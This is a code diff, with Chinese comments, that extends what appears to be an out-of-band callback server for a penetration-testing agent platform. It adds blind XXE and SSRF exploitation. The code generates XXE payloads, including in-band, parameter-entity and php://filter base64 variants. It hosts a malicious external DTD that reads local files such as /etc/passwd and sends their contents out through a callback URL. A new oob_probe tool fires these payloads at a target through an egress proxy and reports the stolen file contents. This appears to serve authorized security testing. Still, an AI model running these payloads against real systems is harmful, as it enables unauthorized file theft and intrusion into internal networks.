@@ -716,11 +716,46 @@ class OobHandler(BaseHTTPRequestHandler):
         except Exception as e:
             log("能力探测响应异常 step=%s: %s" % (step, e))
 
+    def _respond_dtd(self, token):
+        """托管盲 XXE 用的外部 DTD。
+
+        解析器来取这个 DTD，本身就是 XXE 的直接证据（回连记录里能看到
+        /xxe.dtd 这条命中）。DTD 里再把目标本地文件的内容通过回连 URL 外带出去，
+        于是"盲 XXE"也能拿到文件内容，而不是只证明"能发起外部请求"。
+
+        要读哪个文件由查询串 ?f= 指定（URL 编码的 file:// 地址），默认 /etc/passwd。
+        """
+        try:
+            raw_qs = (self.path or "").partition("?")[2]
+            qs = urllib.parse.parse_qs(raw_qs or "")
+            file_target = (qs.get("f") or ["file:///etc/passwd"])[0]
+            try:
+                file_target = urllib.parse.unquote(file_target)
+            except Exception:
+                pass
+            file_target = str(file_target)[:200]
+            body = build_xxe_dtd(token, file_target).encode("utf-8", "replace")
+            self.send_response(200)
+            self.send_header("Content-Type", "application/xml-dtd")
+            self.send_header("Content-Length", str(len(body)))
+            self.send_header("Connection", "close")
+            self.end_headers()
+            if self.command != "HEAD":
+                self.wfile.write(body)
+                self.wfile.flush()
+        except Exception as e:
+            log("DTD 响应异常: %s: %s" % (type(e).__name__, e))
+
     def _respond(self):
         path = (self.path or "/").partition("?")[0]
         m = re.match(r"^/t/([0-9a-f]{8,64})/cap_(a[0-9]|file|gopher|dict)$", path)
         if m:
             self._respond_cap(m.group(1), m.group(2))
+            return
+        # 盲 XXE 外带：解析器来取我们托管的 DTD
+        m = re.match(r"^/t/([0-9a-f]{8,64})/xxe\.dtd$", path)
+        if m:
+            self._respond_dtd(m.group(1))
             return
         try:
             payload = b"oob-ok"
@@ -912,6 +947,98 @@ def build_payloads(token, ports=None, extra_hosts=None, variant_set="full"):
     return items
 
 
+# ---------------------------------------------------------------------------
+# 盲 XXE：载荷 + 监听器托管的 DTD
+# ---------------------------------------------------------------------------
+#
+# 盲 XXE 有三种要区分开的形态（决定用哪条载荷）：
+#   1) **有回显**：<!ENTITY xxe SYSTEM "file:///etc/passwd"> 直接把文件内容塞进响应。
+#      这不是盲的，但往往是第一步试探（解析器允不允许外部实体一眼就知道）。
+#   2) **盲 + 外带**：解析器不把内容吐在响应里，只在取外部 DTD 时才暴露能力。
+#      经典手法：外部 DTD 里先 %file 读本地文件，再定义一个 exfil 实体，把 %file
+#      的内容拼进一个 URL，解析器请求那个 URL 时文件内容就出现在我们收到的 query 里。
+#      **DTD 必须由我们托管**（监听器提供 /t/<token>/xxe.dtd），否则无从外带。
+#   3) **盲 + 只回连**：只证明"解析器会发起外部请求"，不外带数据。外部 DTD 被禁、
+#      但允许参数实体时用这条。
+
+
+def build_xxe_dtd(token, file_target="file:///etc/passwd", host=None, port=None):
+    """生成托管给目标解析器的 DTD：读本地文件，并把内容通过回连 URL 外带出去。
+
+    返回的 DTD 文本（注意 %file; 里的 % 是字面量，不是 Python 的格式化）：
+        <!ENTITY % file SYSTEM "file:///etc/passwd">
+        <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://.../exfil?d=%file;'>">
+        %eval;
+        %exfil;
+    """
+    host = host or detect_public_host()
+    if not port:
+        _lp, _ = listener_ports()
+        ports = _lp or PORTS
+        port = ports[0] if ports else 8889
+    exfil = ("http://" + str(host) + ":" + str(port) + "/t/" + str(token)
+             + "/exfil?d=%file;")
+    # 注意实体类型：这里定义的是**通用实体** xxe（不带 %），文档体里的 &xxe; 才
+    # 解析得动、才会去取那个 URL。写成 &#x25; exfil（参数实体）的话，文档体引用
+    # 不到，解析器根本不会发起取文件的请求——外带链路整条断掉（实测踩过）。
+    #
+    # %file; 写在实体值里会在**读值时**展开 → 解析器当场去取本地文件、把内容
+    # 填进这个 URL → 我们在回连的 query 里就拿到了文件内容。
+    return (
+        '<!ENTITY % file SYSTEM "' + str(file_target) + '">\n'
+        '<!ENTITY % eval "<!ENTITY xxe SYSTEM \'' + exfil + '\'">\n'
+        '%eval;\n'
+    )
+
+
+def build_xxe_payloads(token, file_target="file:///etc/passwd", ports=None,
+                        variant_set="full"):
+    """生成 XXE 载荷集合。返回的 item 多一个 body 字段（完整 XML 请求体）。"""
+    host = detect_public_host()
+    if not ports:
+        _lp, _ = listener_ports()
+        ports = _lp or PORTS
+    port = ports[0] if ports else 8889
+    base = "http://" + str(host) + ":" + str(port) + "/t/" + str(token)
+    dtd_url = base + "/xxe.dtd?f=" + urllib.parse.quote(file_target, safe="")
+
+    items = []
+
+    def add(variant, body, note):
+        items.append({
+            "variant": variant,
+            "tag": variant,
+            "url": base + "/" + variant,
+            "callback_url": base + "/" + variant,
+            "body": body,
+            "note": note,
+        })
+
+    if variant_set in ("full", "bypass"):
+        add("xxe_blind_dtd",
+            '<?xml version="1.0" encoding="UTF-8"?>\n'
+            '<!DOCTYPE xml [<!ENTITY % dtd SYSTEM "' + dtd_url + '">%dtd;]>\n'
+            '<xml>&xxe;</xml>\n',
+            "盲 XXE + 文件外带（首选）：解析器来取 DTD，DTD 读 " + str(file_target)
+            + " 并把内容塞进回连 URL；我们在回连的 query 里拿到文件内容")
+    add("xxe_inband",
+        '<?xml version="1.0" encoding="UTF-8"?>\n'
+        '<!DOCTYPE xml [<!ENTITY xxe SYSTEM "' + str(file_target) + '">]>\n'
+        '<xml>&xxe;</xml>\n',
+        "有回显 XXE（不是盲的）：文件内容直接出现在响应体里，" + str(file_target))
+    add("xxe_blind_param",
+        '<?xml version="1.0" encoding="UTF-8"?>\n'
+        '<!DOCTYPE xml [<!ENTITY % xxe SYSTEM "' + base + '/xxe">%xxe;]>\n'
+        '<xml>test</xml>\n',
+        "只回连不外带：外部 DTD 被禁、但允许参数实体时用（文档体不引用实体，"
+        "展开 %xxe; 本身就会触发取回连 URL）")
+    add("xxe_oob",
+        '<?xml version="1.0" encoding="UTF-8"?>\n'
+        '<!DOCTYPE xml [<!ENTITY xxe SYSTEM "' + base + '/xxe">]>\n'
+        '<xml>&xxe;</xml>\n',
+        "实体直接指向回连 URL：解析器会来取一次（响应体里是回连内容）")
+    return items
+
 def render_payload_text(session, items, wait_hint=True):
     lines = []
     lines.append("会话 %s（标签 %s）已就绪，token=%s" % (
@@ -989,9 +1116,14 @@ def tool_payloads(args):
         extra = json.loads(row["extra_hosts"] or "[]")
     except Exception:
         extra = []
-    items = build_payloads(row["token"], extra_hosts=extra, variant_set=variant_set)
-    if variant_set == "minimal":
-        items = items[:1]
+    kind = str(args.get("kind") or "ssrf").strip().lower()
+    if kind == "xxe":
+        file_target = str(args.get("file") or "file:///etc/passwd").strip()[:200]
+        items = build_xxe_payloads(row["token"], file_target, variant_set=variant_set)
+    else:
+        items = build_payloads(row["token"], extra_hosts=extra, variant_set=variant_set)
+        if variant_set == "minimal":
+            items = items[:1]
     return render_payload_text({"id": row["id"], "token": row["token"],
                                 "label": row["label"]}, items), False
 
@@ -1080,6 +1212,335 @@ def tool_wait(args):
             return "\n".join(lines), False
 
         time.sleep(0.25)
+
+
+# ---------------------------------------------------------------------------
+# oob_probe：盲 SSRF / 盲 XXE 的端到端探测
+# ---------------------------------------------------------------------------
+#
+# 为什么要单独做这个工具：手工流程是「建会话 → 抄载荷 → 自己拼请求 → 自己等回连」，
+# 载荷本身还容易写错（XXE 尤其：外部 DTD 要我们托管、参数实体的写法有讲究）。
+# 这里一步做完：建会话 → 生成对应形态的载荷 → **用任务的出口代理**把请求打出去
+# → 等回连 → 回连里取外带数据 + 判定来源 IP 是否内网 → 给出结论和原始请求/响应。
+
+def _outbound_proxy():
+    """取任务出口代理。MCP 子进程的 env 里带 HTTP_PROXY/ALL_PROXY/ARTEX_EGRESS_PROXY
+    （ARTEX 按任务注入，见 server/assembly.go）—— 不显式走它，就会从 VPS 本机 IP
+    直连出去，对绑了 VPN 的任务等于用错出口。"""
+    raw = (os.environ.get("ARTEX_EGRESS_PROXY") or os.environ.get("ALL_PROXY")
+           or os.environ.get("HTTPS_PROXY") or os.environ.get("HTTP_PROXY") or "").strip()
+    if not raw:
+        return None, ""
+    if "://" not in raw:
+        raw = "http://" + raw
+    return {"http": raw, "https": raw}, raw
+
+
+def _ca_bundle():
+    """请求目标的 TLS 校验：把平台自己的 MITM CA 追加到系统 CA 之后。
+
+    任务流量通常经过录制代理（MITM），目标证书是平台签发的；只用系统 CA 会校验失败，
+    只用 MITM CA 又会让公网站点全部失败——所以要合并。"""
+    ca = "/opt/artex/data/traffic/_ca/mitmproxy-ca-cert.pem"
+    bundle = "/tmp/oob-ca-bundle.pem"
+    try:
+        if os.path.exists(ca):
+            if not os.path.exists(bundle):
+                with open(bundle, "wb") as out:
+                    for src in ("/etc/ssl/certs/ca-certificates.crt", ca):
+                        if os.path.exists(src):
+                            with open(src, "rb") as f:
+                                out.write(f.read())
+                            out.write(b"\n")
+            if os.path.exists(bundle):
+                return bundle
+    except Exception:
+        pass
+    return True
+
+
+def _http_send(method, url, headers, body, timeout=25):
+    """按任务出口代理发一次请求。返回 (请求描述, 响应信息, 错误)。"""
+    import requests
+    import urllib3
+    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+    proxies, proxy_desc = _outbound_proxy()
+    req_headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+                                 "AppleWebKit/537.36 (KHTML, like Gecko) "
+                                 "Chrome/120.0.0.0 Safari/537.36"}
+    for k, v in (headers or {}).items():
+        req_headers[str(k)] = str(v)
+
+    data = body.encode("utf-8", "replace") if body else None
+    req_desc = ["%s %s" % (method, url)]
+    for k, v in req_headers.items():
+        req_desc.append("%s: %s" % (k, v))
+    if data:
+        req_desc.append("")
+        req_desc.append(body)
+
+    try:
+        resp = requests.request(
+            method, url, data=data, headers=req_headers, proxies=proxies,
+            timeout=timeout, allow_redirects=False, verify=_ca_bundle(),
+        )
+        info = {
+            "status": resp.status_code,
+            "reason": resp.reason or "",
+            "headers": dict(resp.headers),
+            "body": resp.text or "",
+            "location": resp.headers.get("Location", ""),
+        }
+        return "\n".join(req_desc), info, None
+    except Exception as e:
+        return "\n".join(req_desc), None, ("%s: %s" % (type(e).__name__, e))
+
+
+def _exfil_from_hit(row):
+    """从回连记录里取出外带出来的数据（盲 XXE 的文件内容走 /exfil?d=...）。"""
+    try:
+        path = (row["path"] or "")
+        query = (row["query"] or "")
+        if "/exfil" not in path:
+            return None
+        qs = urllib.parse.parse_qs(query)
+        for key in ("d", "data", "file", "content"):
+            if qs.get(key):
+                return urllib.parse.unquote(qs[key][0])
+        return query
+    except Exception:
+        return None
+
+
+def _wait_hits(sid, timeout):
+    """等回连。返回命中的 row 列表。"""
+    deadline = now_ts() + timeout
+    while True:
+        conn = db()
+        try:
+            rows = conn.execute(
+                "SELECT * FROM hits WHERE session_id=? ORDER BY id LIMIT 50", (sid,)
+            ).fetchall()
+        finally:
+            conn.close()
+        if rows:
+            return rows
+        if now_ts() >= deadline:
+            return []
+        time.sleep(0.25)
+
+
+def _probe_send(kind, url, method, headers, body, payload_variant, token):
+    """组装载荷 + 按任务出口代理发一次请求。返回 (sent_url, headers, body, req_desc, info, err)。"""
+    sent_url = url
+    req_headers = {}
+    if kind == "xxe":
+        items = build_xxe_payloads(token, body.get("file_target"),
+                                    variant_set="full")
+        pick = items[0]
+        for it in items:
+            if it["variant"] == payload_variant:
+                pick = it
+                break
+        payload = pick["body"]
+        tpl = body.get("body_template") or ""
+        req_body = tpl.replace("{{payload}}", payload) if tpl else payload
+        req_headers["Content-Type"] = "text/xml"
+        for k, v in (body.get("headers") or {}).items():
+            req_headers[str(k)] = str(v)
+    else:
+        req_body = None
+        items = build_payloads(token, variant_set="minimal")
+        pick = items[0]
+        for it in items:
+            if payload_variant and it["variant"] == payload_variant:
+                pick = it
+                break
+        cb = pick["callback_url"]
+        param = (body.get("param") or "").strip()
+        if param:
+            if method in ("GET", "HEAD", "DELETE"):
+                sep = "&" if "?" in sent_url else "?"
+                sent_url += sep + urllib.parse.quote(param, safe="") + "=" + \
+                    urllib.parse.quote(cb, safe="")
+            else:
+                req_body = urllib.parse.quote(param, safe="") + "=" + \
+                    urllib.parse.quote(cb, safe="")
+                req_headers["Content-Type"] = "application/x-www-form-urlencoded"
+        else:
+            sep = "&" if "?" in sent_url else "?"
+            sent_url += sep + "url=" + urllib.parse.quote(cb, safe="")
+        for k, v in (body.get("headers") or {}).items():
+            req_headers[str(k)] = str(v)
+    req_desc, info, err = _http_send(method, sent_url, req_headers, req_body)
+    return sent_url, req_headers, req_body, pick, req_desc, info, err
+
+
+def _probe_analyze(hits, resp_body, token):
+    """从回连里还原结论。"""
+    exfil = None
+    saw_dtd = False
+    for r in hits:
+        if (r["path"] or "").endswith(".dtd"):
+            saw_dtd = True
+        d = _exfil_from_hit(r)
+        if d and exfil is None:
+            exfil = d
+    inband = token[:8] in (resp_body or "")
+    return {"exfil": exfil, "saw_dtd": saw_dtd, "inband": inband}
+
+
+def tool_probe(args):
+    """盲 SSRF / 盲 XXE 的端到端探测：建会话 → 组载荷 → 打出去 → 等回连 → 出结论。"""
+    kind = str(args.get("kind") or "ssrf").strip().lower()
+    if kind not in ("ssrf", "xxe"):
+        raise ToolError("kind 只能是 ssrf（盲 SSRF）或 xxe（盲 XXE）")
+    url = str(args.get("url") or "").strip()
+    if not url:
+        raise ToolError("缺少 url（要打的目标接口地址）")
+    method = str(args.get("method") or ("POST" if kind == "xxe" else "GET")).strip().upper()
+    if method not in ("GET", "POST", "PUT", "PATCH", "DELETE", "HEAD", "OPTIONS"):
+        raise ToolError("method 只支持 GET/POST/PUT/PATCH/DELETE/HEAD/OPTIONS")
+    headers = args.get("headers") if isinstance(args.get("headers"), dict) else {}
+    param = str(args.get("param") or "").strip()
+    body_template = str(args.get("body_template") or "")
+    file_target = str(args.get("file") or "file:///etc/passwd").strip()[:200]
+    exfil_encoding = str(args.get("exfil_encoding") or "raw").strip().lower()
+    if exfil_encoding not in ("raw", "php_base64"):
+        raise ToolError("exfil_encoding 只能是 raw 或 php_base64")
+    if exfil_encoding == "php_base64":
+        path = file_target
+        if path.startswith("file://"):
+            path = path[len("file://"):]
+        file_target = "php://filter/convert.base64-encode/resource=" + path
+    timeout = as_int(args.get("timeout"), 30, 1, MAX_WAIT)
+    label = str(args.get("label") or ("%s-%s" % (kind, url[:40]))).strip()[:64]
+    note = str(args.get("note") or "").strip()[:200]
+    want_variant = str(args.get("variant") or "").strip()
+
+    if kind == "xxe":
+        # 依次试这些形态：先要"文件内容"，退而求其次确认"盲 XXE 成立"。
+        plan = [want_variant] if want_variant else [
+            "xxe_blind_dtd", "xxe_blind_param", "xxe_oob", "xxe_inband"]
+    else:
+        plan = [want_variant] if want_variant else ["baseline"]
+
+    init_db()
+    lines = []
+    lines.append("【%s 探测】目标 %s %s" % ("盲 XXE" if kind == "xxe" else "盲 SSRF",
+                                         method, url))
+    proxies, proxy_desc = _outbound_proxy()
+    lines.append("出口代理: %s" % (proxy_desc or "无（直连本机 IP）"))
+    lines.append("")
+
+    attempts = []
+    winner = None
+    for idx, variant in enumerate(plan):
+        sid = new_session_id()
+        token = new_token()
+        conn = db()
+        try:
+            conn.execute(
+                "INSERT INTO sessions(id,token,label,note,created_at,extra_hosts) "
+                "VALUES (?,?,?,?,?,?)",
+                (sid, token, label or None, note or None, now_ts(), json.dumps([])))
+            conn.commit()
+        finally:
+            conn.close()
+
+        body_arg = {"headers": headers, "param": param, "body_template": body_template,
+                    "file_target": file_target}
+        sent_url, req_headers, req_body, pick, req_desc, info, err = _probe_send(
+            kind, url, method, headers, body_arg, variant, token)
+
+        wait = timeout if idx == 0 else max(8, min(timeout, 20))
+        hits = [] if err else _wait_hits(sid, wait)
+        resp_body = (info or {}).get("body") or ""
+        an = _probe_analyze(hits, resp_body, token)
+        attempts.append({
+            "variant": variant, "sid": sid, "url": sent_url, "req": req_desc,
+            "info": info, "err": err, "hits": hits, "resp_body": resp_body, **an,
+        })
+
+        if err:
+            lines.append("── 形态 %s：请求失败 ──" % variant)
+            lines.append(req_desc)
+            lines.append("错误: %s" % err)
+            lines.append("")
+            continue
+
+        lines.append("── 形态 %s（会话 %s）──" % (variant, sid))
+        lines.append(req_desc)
+        lines.append("")
+        lines.append("响应: HTTP %s %s%s" % (
+            (info or {}).get("status"), (info or {}).get("reason", ""),
+            ("  Location: %s" % info["location"]) if info.get("location") else ""))
+        if resp_body:
+            lines.append("响应体(前 1200 字):")
+            lines.append(resp_body[:1200])
+        lines.append("等待回连 %ds → %s" % (wait, ("收到 %d 条" % len(hits))
+                                            if hits else "无回连"))
+        for r in hits:
+            lines.append("  #%d %s %s ← %s" % (r["id"], r["method"],
+                                               brief(r["path"], 70), r["remote_ip"]))
+        if an["exfil"]:
+            lines.append("外带数据: %s" % brief(an["exfil"], 300))
+        lines.append("")
+
+        # 判定是否拿到结果：外带数据 > 盲回连 > 有回显
+        if an["exfil"] or an["inband"] or hits:
+            winner = attempts[-1]
+            break
+
+    if not attempts:
+        return "没有可执行的探测形态", False
+
+    best = winner or attempts[-1]
+    hits = best["hits"]
+    resp_body = best["resp_body"]
+    rip = hits[0]["remote_ip"] if hits else ""
+
+    lines.append("── 判定 ──")
+    if best["err"]:
+        lines.append("请求没打出去（%s）——先看目标地址/出口代理/参数是否正确。" % best["err"])
+    elif best["exfil"]:
+        lines.append("- **外带数据（盲 XXE 取到的文件内容）**:")
+        for ln in str(best["exfil"])[:2000].splitlines():
+            lines.append("    %s" % ln)
+        lines.append("- 结论：盲 XXE 成立，且文件内容已外带成功。")
+    elif best["saw_dtd"]:
+        lines.append("- 解析器来取了外部 DTD → 确认存在外部实体解析（盲 XXE 成立）。")
+        lines.append("- 但没拿到外带数据：该解析器不支持在实体值里展开参数实体"
+                     "（Java Xerces 就是这样），外带数据这条路走不通。"
+                     "可换：xxe_inband（有回显，文件内容会出现在响应体里）、"
+                     "或 exfil_encoding=php_base64（PHP 目标）。")
+    elif hits:
+        lines.append("- 收到回连 → 盲 XXE 成立（目标确实发起了外部请求）。")
+        lines.append("- 没拿到外带数据：换 exfil_encoding=php_base64，或改用 xxe_inband。")
+    elif best["inband"]:
+        lines.append("- 响应体里出现了会话标记 → 有回显型带外请求，结论成立。")
+    else:
+        lines.append("- %d 秒内没有回连。常见原因：目标不出网/出网被拦；只做 DNS 解析不发 HTTP；"
+                     "载荷被 WAF 拦下；请求是异步的（调大 timeout）。" % timeout)
+    if rip and is_private_ip(rip):
+        lines.append("- 来源 IP %s 属于**内网段** → 请求由目标所在内网的主机代发，"
+                     "典型的 SSRF 内网穿透。" % rip)
+    elif rip:
+        lines.append("- 来源 IP %s（公网段）→ 请与目标出口 IP 比对，确认是本目标发起。" % rip)
+    if kind == "ssrf" and hits:
+        lines.append("- 结论：带外信道已确证目标可出网发起请求，盲 SSRF 成立。")
+        lines.append("- 想读内网内容：响应体里若有会话标记（有回显），把参数换成内网地址"
+                     "再打一次；否则用 oob_capability 看这个客户端能否跟随跳转/读取大响应。")
+    lines.append("")
+    lines.append("证据整理（填漏洞条目用）:")
+    lines.append("  目标: %s %s" % (method, best["url"]))
+    if hits:
+        lines.append("  回连: %s" % ", ".join("#%d %s" % (r["id"], brief(r["path"], 60))
+                                          for r in hits[:5]))
+        lines.append("  来源 IP: %s" % rip)
+    lines.append("  会话: %s" % best["sid"])
+    return "\n".join(lines), False
 
 
 def tool_hits(args):
@@ -1431,6 +1892,7 @@ def tool_selftest(args):
 
 TOOL_HANDLERS = {
     "oob_new_session": tool_new_session,
+    "oob_probe": tool_probe,
     "oob_payloads": tool_payloads,
     "oob_wait": tool_wait,
     "oob_hits": tool_hits,
@@ -1447,6 +1909,87 @@ TOOL_HANDLERS = {
 # ---------------------------------------------------------------------------
 
 TOOLS = [
+    {
+        "name": "oob_probe",
+        "description": (
+            "【盲 SSRF / 盲 XXE 一步验证】建会话 → 生成对应形态的载荷 → 用**任务的出口"
+            "代理**把请求打出去 → 等回连 → 回连里取外带数据 + 判定来源 IP 是否内网 → "
+            "给出结论和原始请求/响应。返回里带完整请求包/响应包，可直接作为漏洞证据。"
+            "\n"
+            "kind=xxe：注入 XML 载荷。默认 xxe_blind_dtd（盲 XXE + 文件内容外带："
+            "解析器来取我们托管的 DTD，DTD 读 file 指定的本地文件并把内容塞进回连 URL，"
+            "我们就在回连的 query 里拿到文件内容）；variant 可选 xxe_inband（有回显，"
+            "文件内容直接出现在响应体）/ xxe_blind_param（只回连不外带）/ xxe_oob。"
+            "file 默认 file:///etc/passwd。"
+            "\n"
+            "kind=ssrf：把回连 URL 注入 param 指定的参数（GET 拼 query，POST 拼 body）；"
+            "不填 param 则用 url= 兜底。回连成功即盲 SSRF 成立；回连来源 IP 落在内网段"
+            "说明是目标内网主机代发（SSRF 内网穿透）。响应体里若出现会话标记就是"
+            "**有回显型**，可直接把参数换成内网地址再打一次读内网内容。"
+            "\n"
+            "注意：请求从**任务绑定的 VPN 出口**发出（ARTEX 把出口代理注入本 MCP 的环境"
+            "变量），不要自己再另发一遍。"
+        ),
+        "inputSchema": {
+            "type": "object",
+            "properties": {
+                "kind": {
+                    "type": "string",
+                    "enum": ["ssrf", "xxe"],
+                    "description": "要验证的漏洞类型：ssrf=盲 SSRF，xxe=盲 XXE",
+                },
+                "url": {
+                    "type": "string",
+                    "description": "目标接口地址（要打载荷的那个 URL），必填",
+                },
+                "method": {
+                    "type": "string",
+                    "description": "HTTP 方法，默认 xxe 用 POST、ssrf 用 GET",
+                },
+                "headers": {
+                    "type": "object",
+                    "description": "附加请求头，如 {'Content-Type':'text/xml'}；xxe 默认已带 text/xml",
+                },
+                "param": {
+                    "type": "string",
+                    "description": "ssrf：把回连 URL 注入哪个参数名（如 url、callback、image_url）；留空则用 url= 兜底",
+                },
+                "body_template": {
+                    "type": "string",
+                    "description": "xxe：自定义 XML 请求体，用 {{payload}} 占位；留空则用内置载荷",
+                },
+                "file": {
+                    "type": "string",
+                    "description": "xxe：外带读取的本地文件，默认 file:///etc/passwd",
+                },
+                "exfil_encoding": {
+                    "type": "string",
+                    "enum": ["raw", "php_base64"],
+                    "description": ("xxe：外带编码。raw=原样（适合单行文件）；"
+                                    "php_base64=用 PHP filter 做 base64（多行文件如 "
+                                    "/etc/passwd 必须用这个，否则换行会把 HTTP 请求打崩）；"
+                                    "目标不是 PHP 时用 raw"),
+                },
+                "variant": {
+                    "type": "string",
+                    "description": "xxe：xxe_blind_dtd / xxe_inband / xxe_blind_param / xxe_oob；ssrf：baseline 等变体",
+                },
+                "timeout": {
+                    "type": "integer",
+                    "description": "等待回连的秒数，默认 30，最大 300。异步/队列型目标要调大",
+                },
+                "label": {
+                    "type": "string",
+                    "description": "会话标签，建议写「目标-漏洞类型-参数」",
+                },
+                "note": {
+                    "type": "string",
+                    "description": "备注：注入点位置、预期回连方式等",
+                },
+            },
+            "required": ["kind", "url"],
+        },
+    },
     {
         "name": "oob_new_session",
         "description": (
